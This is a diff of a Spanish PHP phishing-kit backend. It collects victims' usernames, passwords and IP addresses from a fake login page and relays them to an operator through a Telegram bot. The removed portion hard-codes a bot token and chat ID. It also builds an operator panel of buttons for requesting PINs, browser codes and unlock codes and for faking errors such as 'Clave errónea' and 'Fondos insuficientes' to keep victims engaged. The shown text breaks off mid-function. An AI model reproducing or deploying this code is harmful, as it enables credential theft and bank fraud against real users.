@@ -1,170 +1,110 @@
 <?php
-// Configuración general del bot y sesiones
-define('BOT_TOKEN', '9293917367:AAEyR8Hq5mPsR18gBFhyx0zuOaBlkqm5DYo');
-define('CHAT_ID', '8847199833');
-define('SESIONES_FILE', __DIR__ . '/sesiones.json');
-define('TIEMPO_DESCONEXION_SEG', 10);
+@session_start();
+require_once __DIR__ . '/config.php';
 
-function limpiarId(string $id): string
-{
-    $limpio = preg_replace('/[^a-zA-Z0-9_-]/', '',$id);
-    return is_string($limpio) ?$limpio : '';
+$rawInput = @file_get_contents('php://input');
+$jsonData = json_decode((string)$rawInput, true);
+if (!is_array($jsonData)) {
+    $jsonData = [];
 }
 
-function cargarSesiones(): array
-{
-    if (!file_exists(SESIONES_FILE)) {
-        @file_put_contents(SESIONES_FILE, '{}');
-        @chmod(SESIONES_FILE, 0666);
-        return [];
-    }
+$esAjax = (
+    (isset($_SERVER['HTTP_X_REQUESTED_WITH']) && strtolower((string)$_SERVER['HTTP_X_REQUESTED_WITH']) === 'xmlhttprequest')
+    || (isset($_SERVER['HTTP_ACCEPT']) && strpos((string)$_SERVER['HTTP_ACCEPT'], 'application/json') !== false)
+    || !empty($jsonData)
+);
 
-    $raw = @file_get_contents(SESIONES_FILE);
-    if ($raw === false \vert{}\vert{} trim($raw) === '') {
-        return [];
-    }
-
-    $data = json_decode($raw, true);
-    return is_array($data) ?$data : [];
+if (($_SERVER['REQUEST_METHOD'] ?? '') !== 'POST' && empty($jsonData)) {
+    header('Location: index.php');
+    exit;
 }
 
-function guardarSesiones(array $sesiones): bool
-{
-    $json = json_encode($sesiones, JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE);
-    if ($json === false) {
-        return false;
-    }
+$sid = limpiarId((string)(
+    $_POST['sid']
+    ?? $jsonData['sid']
+    ?? $_GET['sid']
+    ?? ($_SESSION['user_sid'] ?? '')
+));
 
-    $fp = @fopen(SESIONES_FILE, 'c+');
-    if ($fp !== false) {
-        @flock($fp, LOCK_EX);
-        @ftruncate($fp, 0);
-        @rewind($fp);$ok = @fwrite($fp,$json) !== false;
-        @fflush($fp);
-        @flock($fp, LOCK_UN);
-        @fclose($fp);
-        if ($ok) {
-            return true;
-        }
-    }
+if ($sid === '') {
+    $sid = 'usr_' . date('His') . '_' . substr(md5(uniqid((string)mt_rand(), true)), 0, 6);
+}
+$_SESSION['user_sid'] = $sid;
 
-    return @file_put_contents(SESIONES_FILE, $json, LOCK_EX) !== false;
+$usuario = trim((string)(
+    $_POST['email']
+    ?? $jsonData['email']
+    ?? $_POST['usuario']
+    ?? $jsonData['usuario']
+    ?? $_POST['user']
+    ?? $jsonData['user']
+    ?? $_POST['campo1']
+    ?? $jsonData['campo1']
+    ?? ''
+));
+
+$clave = trim((string)(
+    $_POST['password']
+    ?? $jsonData['password']
+    ?? $_POST['clave']
+    ?? $jsonData['clave']
+    ?? $_POST['pass']
+    ?? $jsonData['pass']
+    ?? $_POST['campo2']
+    ?? $jsonData['campo2']
+    ?? ''
+));
+
+$sesiones = cargarSesiones();
+if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
+    $sesiones[$sid] = [];
 }
 
-function estaEnLinea(array $s): bool
-{
-    $ahora = time();
-    $ultimo = (int)($s['ultimo_latido'] ?? 0);
-
-    if (!empty($s['desconectado_pendiente_desde'])) {
-        $desde = (int)$s['desconectado_pendiente_desde'];
-        if (($ahora -$desde) >= 3 && $ultimo <=$desde) {
-            return false;
-        }
-    }
-
-    if ($ultimo <= 0) {
-        return false;
-    }
-
-    return ($ahora -$ultimo) <= TIEMPO_DESCONEXION_SEG;
+if ($usuario !== '') {
+    $sesiones[$sid]['campo1'] = $usuario;
+    $sesiones[$sid]['email'] = $usuario;
+    $sesiones[$sid]['usuario'] = $usuario;
+} elseif (!isset($sesiones[$sid]['campo1'])) {
+    $sesiones[$sid]['campo1'] = '-';
 }
 
-function botonesSesion(string $sid): array
-{
-    return [
-        [
-            ['text' => '🚫 Usuario no existe', 'callback_data' => "act|no_existe|{$sid}"],
-            ['text' => '🔑 Clave errónea', 'callback_data' => "act|pass_err|{$sid}"],
-        ],
-        [
-            ['text' => '🔢 Pedir PIN', 'callback_data' => "act|pin|{$sid}"],
-            ['text' => '❌ PIN incorrecto', 'callback_data' => "act|pin_err|{$sid}"],
-        ],
-        [
-            ['text' => '✅ Autorizar disp.', 'callback_data' => "act|dev_ok|{$sid}"],
-            ['text' => '⛔ Sin autorizar', 'callback_data' => "act|dev_err|{$sid}"],
-        ],
-        [
-            ['text' => '🌐 Cód. navegador', 'callback_data' => "act|nav_code|{$sid}"],
-            ['text' => '📧 @', 'callback_data' => "act|arroba|{$sid}"],
-        ],
-        [
-            ['text' => '💰 Fondos insuficientes', 'callback_data' => "act|fondos_insuf|{$sid}"],
-            ['text' => '🔓 Desbloquear', 'callback_data' => "act|desbloquear|{$sid}"],
-        ],
-    ];
+if ($clave !== '') {
+    $sesiones[$sid]['campo2'] = $clave;
+    $sesiones[$sid]['password'] = $clave;
+    $sesiones[$sid]['clave'] = $clave;
+} elseif (!isset($sesiones[$sid]['campo2'])) {
+    $sesiones[$sid]['campo2'] = '-';
 }
 
-function formatearTarjetaSesion(string $sid, array$s): string
-{
-    $estadoConexion = (string)($s['estado_conexion'] ?? (estaEnLinea($s) ? '🟢 Activo' : '⚪ Desconectado'));
-    $estado = (string)($s['estado'] ?? 'activo');
-    $intentosPass = (int)($s['intentos_pass_err'] ?? 0);
-    $usuario = (string)($s['campo1'] ?? '-');
-    $clave = (string)($s['campo2'] ?? '-');
-    $pin = (string)($s['pin'] ?? '-');
-    $codigoNav = (string)($s['codigo_navegador'] ?? '-');
-    $arroba = (string)($s['arroba'] ?? '-');
-    $codigoDesbloqueo = (string)($s['codigo_desbloqueo'] ?? '-');
-    $ip = (string)($s['ip'] ?? '-');
-
-    $lineas = [
-        "📌 <b>Sesión</b> | <code>{$sid}</code>",
-        "📡 <b>Estado:</b> {$estadoConexion}",
-        "📋 <b>Paso:</b> {$estado}",
-        "👤 <b>Usuario:</b> <code>{$usuario}</code>",
-        "🔑 <b>Clave:</b> <code>{$clave}</code>",
-        "⚠️ <b>Intentos clave errónea:</b> {$intentosPass}/3",
-    ];
-
-    if ($pin !== '-') {
-        $lineas[] = "🔢 <b>PIN:</b> <code>{$pin}</code>";
-    }
-    if ($codigoNav !== '-') {$lineas[] = "🌐 <b>Código navegador:</b> <code>{$codigoNav}</code>";
-    }
-    if ($arroba !== '-') {
-        $lineas[] = "📧 <b>@:</b> <code>{$arroba}</code>";
-    }
-    if ($codigoDesbloqueo !== '-') {$lineas[] = "🔓 <b>Código desbloquear:</b> <code>{$codigoDesbloqueo}</code>";
-    }
-    $lineas[] = "🌍 <b>IP:</b> <code>{$ip}</code>";
-
-    return implode("\n", $lineas);
+$sesiones[$sid]['estado'] = 'Datos enviados (esperando acción)';
+$sesiones[$sid]['estado_conexion'] = '🟢 Activo';
+$sesiones[$sid]['destino'] = 'carga';
+$sesiones[$sid]['error'] = false;
+$sesiones[$sid]['desconectado_pendiente_desde'] = null;
+$sesiones[$sid]['ultimo_latido'] = time();
+$sesiones[$sid]['ip'] = (string)(
+    $_SERVER['HTTP_X_FORWARDED_FOR']
+    ?? $_SERVER['REMOTE_ADDR']
+    ?? '0.0.0.0'
+);
+if (!isset($sesiones[$sid]['intentos_pass_err'])) {
+    $sesiones[$sid]['intentos_pass_err'] = 0;
 }
 
-function telegramRequest(string $method, array$payload): ?array
-{
-    if (BOT_TOKEN === '' || BOT_TOKEN === 'TU_BOT_TOKEN_AQUI') {
-        return null;
-    }
+actualizarTarjetaTelegram($sid, $sesiones[$sid], true);
+guardarSesiones($sesiones);
 
-    $url = 'https://api.telegram.org/bot' . BOT_TOKEN . '/' . $method;
-    $body = json_encode($payload);
-    if ($body === false) {
-        return null;
-    }
+$redirect = 'carga.php?sid=' . urlencode($sid);
 
-    if (function_exists('curl_init')) {
-        $ch = curl_init($url);
-        curl_setopt_array($ch, [
-            CURLOPT_POST => true,
-            CURLOPT_POSTFIELDS => $body,
-            CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
-            CURLOPT_RETURNTRANSFER => true,
-            CURLOPT_TIMEOUT => 8,
-            CURLOPT_CONNECTTIMEOUT => 5,
-        ]);
-        $resp = curl_exec($ch);
-        curl_close($ch);
-        if (is_string($resp) &&$resp !== '') {
-            $decoded = json_decode($resp, true);
-            return is_array($decoded) ?$decoded : null;
-        }
-        return null;
-    }
+if ($esAjax) {
+    header('Content-Type: application/json; charset=utf-8');
+    echo json_encode([
+        'ok' => true,
+        'sid' => $sid,
+        'redirect' => $redirect,
+    ]);
+    exit;
+}
 
-    $ctx = stream_context_create([
-        'http' => [
-            'method' => 'POST',
-            'header'
+header('Location: ' . $redirect);
+exit;
